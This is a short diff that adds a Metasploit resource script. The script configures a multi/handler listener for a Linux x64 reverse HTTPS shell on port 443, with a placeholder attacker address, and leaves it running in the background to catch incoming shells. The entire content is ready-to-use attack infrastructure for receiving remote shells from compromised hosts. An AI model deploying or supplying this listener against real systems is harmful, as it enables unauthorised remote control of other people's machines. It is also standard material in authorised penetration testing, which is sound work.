@@ -1,0 +1,6 @@
+use exploit/multi/handler
+set payload linux/x64/shell/reverse_https
+set LHOST YOUR_IP
+set LPORT 443
+set ExitOnSession false
+run -j
